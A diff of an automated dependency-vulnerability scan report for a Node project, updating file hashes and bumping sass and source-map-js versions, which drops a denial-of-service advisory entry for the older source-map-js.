-,"versionStartIncluding":"4.0.0","versionEndExcluding":"4.0.4"                        }
-                    }                ]
-                }            ]        },{
+        },{
             "isVirtual": false,
             "fileName": "pieSpec.js",
             "filePath": "\/github\/workspace\/omod\/node_modules\/compass-mixins\/test\/css3\/pieSpec.js"
@@ -16918,9 +16008,9 @@
             "isVirtual": false,
             "fileName": "quick-sort.js",
             "filePath": "\/github\/workspace\/omod\/node_modules\/source-map-js\/lib\/quick-sort.js"
-,"md5": "ace64c2b979c64ee72d7f445c6142601",
-            "sha1": "1df82889f3320d0699f700e4adfe367d30bb751f",
-            "sha256": "72ed4911cdc72232cac53cac995e28e865cd4302186173bba74ff6436c089915"            ,"evidenceCollected": {
+,"md5": "16878a35128816b41dcaabd8e9f1fa81",
+            "sha1": "ac5ad373a2e23f17093ed02ff9fa11ea29888310",
+            "sha256": "1e2857cc4f6c9c36b764ce529f39b9243bed27aed809e895d7cec04c8a869266"            ,"evidenceCollected": {
                 "vendorEvidence": [
                 ],
                 "productEvidence": [
@@ -17933,9 +17023,9 @@
             "isVirtual": false,
             "fileName": "sass.dart.js",
             "filePath": "\/github\/workspace\/omod\/node_modules\/sass\/sass.dart.js"
-,"md5": "2c392da05977d40d96021d4e9d24bd5e",
-            "sha1": "78643c8905dfd19ccc2e48a108f868b5dd85eb3b",
-            "sha256": "3583793587912f86d95f9e04a1a73b17164a08813f8a95ae5d1d39c3a21dbbbd"            ,"evidenceCollected": {
+,"md5": "8729ef5eaa382b54d4d599c8aa4ddba5",
+            "sha1": "8e38981beeae0420b959d94280e996719593a52f",
+            "sha256": "091759f973a70eae251cd02b2888a61172fcb76e5b1185a236df39508c64297e"            ,"evidenceCollected": {
                 "vendorEvidence": [
                 ],
                 "productEvidence": [
@@ -17991,8 +17081,8 @@
 
         },{
             "isVirtual": true,
-            "fileName": "sass:1.87.0",
-            "filePath": "\/github\/workspace\/omod\/package-lock.json?\/sass:1.87.0"
+            "fileName": "sass:1.99.0",
+            "filePath": "\/github\/workspace\/omod\/package-lock.json?\/sass:1.99.0"
 ,"description": "A pure JavaScript implementation of Sass.","license": "MIT"            ,"projectReferences": [
                 "${project.artifactId}:${project.version}"
             ]
@@ -18070,13 +17160,13 @@
                         "confidence": "HIGHEST",
                         "source": "package.json",
                         "name": "version",
-                        "value": "1.87.0"
+                        "value": "1.99.0"
                     }
                 ]
             }
                 ,"packages": [
                     {
-                        "id": "pkg:npm\/sass@1.87.0"
+                        "id": "pkg:npm\/sass@1.99.0"
 ,"confidence": "HIGHEST"                    }
             ]
         },{
@@ -18843,9 +17933,9 @@
             "isVirtual": false,
             "fileName": "source-map-consumer.js",
             "filePath": "\/github\/workspace\/omod\/node_modules\/source-map-js\/lib\/source-map-consumer.js"
-,"md5": "30543b0d56ae204cfdbee13c90ea1f0d",
-            "sha1": "9aeb708a82caa21b406aa4488525a28a6855ba0d",
-            "sha256": "78f7a8f6d20f51a99a9cbd8d552321b1a72de9b9fb9c39dbeb27dc84eb2eade5"            ,"evidenceCollected": {
+,"md5": "20650954eb8871793db790ae4070ca26",
+            "sha1": "4466d7c908c0a23f2307343f6759a0485c793a71",
+            "sha256": "9ad10db386da13c1f95e6a680d6298dbb306c77f57a9a3539e4595b723a7654b"            ,"evidenceCollected": {
                 "vendorEvidence": [
                 ],
                 "productEvidence": [
@@ -18858,9 +17948,9 @@
             "isVirtual": false,
             "fileName": "source-map-generator.js",
             "filePath": "\/github\/workspace\/omod\/node_modules\/source-map-js\/lib\/source-map-generator.js"
-,"md5": "92a05c0eb9568b0b153ac667a4e54713",
-            "sha1": "8fcba0871fd8a25fd17cab19a2fd3a082ba3d639",
-            "sha256": "645482e8d23fd49cd025a0ad07c2e2beb173995138370d6a73e596e18e889bd8"            ,"evidenceCollected": {
+,"md5": "9ce3d71395fddca35fb02736d0106596",
+            "sha1": "3e498caacd6b9f4a463459bec686a4e11493b75f",
+            "sha256": "07894c9ea1e674263e2e7694d43d4fb935e98549b93946205b9536c1420696c0"            ,"evidenceCollected": {
                 "vendorEvidence": [
                 ],
                 "productEvidence": [
@@ -18871,21 +17961,21 @@
 
         },{
             "isVirtual": true,
-            "fileName": "source-map-js:1.2.1",
-            "filePath": "\/github\/workspace\/omod\/package-lock.json?\/source-map-js:1.2.1"
+            "fileName": "source-map-js:1.2.2",
+            "filePath": "\/github\/workspace\/omod\/package-lock.json?\/source-map-js:1.2.2"
 ,"description": "Generates and consumes source maps","license": "BSD-3-Clause"            ,"projectReferences": [
                 "${project.artifactId}:${project.version}"
-,                "${project.artifactId}:${project.version}\/sass:1.87.0"
+,                "${project.artifactId}:${project.version}\/sass:1.99.0"
             ]
             ,"relatedDependencies": [
   {
                     "isVirtual": true,
-                    "fileName": "source-map-js:1.2.1",
-                    "filePath": "\/github\/workspace\/omod\/package-lock.json?sass:1.87.0\/source-map-js:>=0.6.2 <2.0.0"
+                    "fileName": "source-map-js:1.2.2",
+                    "filePath": "\/github\/workspace\/omod\/package-lock.json?sass:1.99.0\/source-map-js:>=0.6.2 <2.0.0"
 ,
                     "packageIds": [
                             {
-                                "id": "pkg:npm/source-map-js@1.2.1"
+                                "id": "pkg:npm/source-map-js@1.2.2"
                             }
                     ]
                 }
@@ -18943,63 +18033,16 @@
                         "confidence": "HIGHEST",
                         "source": "package.json",
                         "name": "version",
-                        "value": "1.2.1"
+                        "value": "1.2.2"
                     }
                 ]
             }
                 ,"packages": [
                     {
-                        "id": "pkg:npm\/source-map-js@1.2.1"
+                        "id": "pkg:npm\/source-map-js@1.2.2"
 ,"confidence": "HIGHEST"                    }
             ]
-            ,"vulnerabilities": [
- {
-                "source": "NPM",
-                "name": "GHSA-68fv-2mgg-jv7q",
-"unscored": "true", "severity" : "high",
-                    "cvssv3": {
-                        "baseScore": 7.5
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"scope": "UNCHANGED"
-                        ,"confidentialityImpact": "NONE"
-                        ,"integrityImpact": "NONE"
-                        ,"availabilityImpact": "HIGH"
-                        ,"baseSeverity": "HIGH"
-,"version": "3.1"                    },
-                    "cwes": [
-                        "CWE-1284"                    ],
-                "description": "source-map-js through 1.2.1 fails to validate the per-section offset line value in indexed source maps, allowing attackers to specify arbitrary numeric values. Attackers can supply extremely large offset line values that cause synchronous event loop blocking for extended periods, preventing the service from handling other requests.",
-                "notes": "",
-                "references": [
- {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/7rulnik\/source-map-js\/releases\/tag\/v1.2.2","name": "https:\/\/github.com\/7rulnik\/source-map-js\/releases\/tag\/v1.2.2"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/7rulnik\/source-map-js\/issues\/76","name": "https:\/\/github.com\/7rulnik\/source-map-js\/issues\/76"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/7rulnik\/source-map-js","name": "https:\/\/github.com\/7rulnik\/source-map-js"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/www.vulncheck.com\/advisories\/source-map-js-through-1.2.1-event-loop-denial-of-service","name": "https:\/\/www.vulncheck.com\/advisories\/source-map-js-through-1.2.1-event-loop-denial-of-service"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/advisories\/GHSA-68fv-2mgg-jv7q","name": "https:\/\/github.com\/advisories\/GHSA-68fv-2mgg-jv7q"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/7rulnik\/source-map-js\/commit\/cf7658058ceeaa8619d5ae0ec90be6905209d016","name": "https:\/\/github.com\/7rulnik\/source-map-js\/commit\/cf7658058ceeaa8619d5ae0ec90be6905209d016"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/7rulnik\/source-map-js\/pull\/79","name": "https:\/\/github.com\/7rulnik\/source-map-js\/pull\/79"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/7rulnik\/source-map-js\/blob\/c1cd8904bb7bd0c7fb5879fcda48134d82a27934\/lib\/source-node.js#L115-L118","name": "https:\/\/github.com\/7rulnik\/source-map-js\/blob\/c1cd8904bb7bd0c7fb5879fcda48134d82a27934\/lib\/source-node.js#L115-L118"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-93749","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-93749"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:*:source-map-js:\\>\\=1.0.0\\<1.2.2:*:*:*:*:*:*:*"
-                        }
-                    }                ]
-                }            ]        },{
+        },{
             "isVirtual": false,
             "fileName": "source-map.js",
             "filePath": "\/github\/workspace\/omod\/node_modules\/source-map-js\/source-map.js"
@@ -19018,9 +18061,9 @@
             "isVirtual": false,
             "fileName": "source-node.js",
             "filePath": "\/github\/workspace\/omod\/node_modules\/source-map-js\/lib\/source-node.js"
-,"md5": "c53b081a390b23d134d60c390843b5de",
-            "sha1": "380a1badcbfc18aa40dc5b9ea4cee52dc33ab29c",
-            "sha256": "b45db8183550ca1e6259976f6ceee89f6764360c56cf206701bd2f7471144e31"            ,"evidenceCollected": {
+,"md5": "73f812e31138f4f13efb809147607284",
+            "sha1": "e57d5f438db0aed840e2268f5fa7266af9b1d71e",
+            "sha256": "d1a0ef136bf0e974ba956506c88e91fef5d8681bbf10c486ff9566a7d6d76f3c"            ,"evidenceCollected": {
                 "vendorEvidence": [
                 ],
                 "productEvidence": [
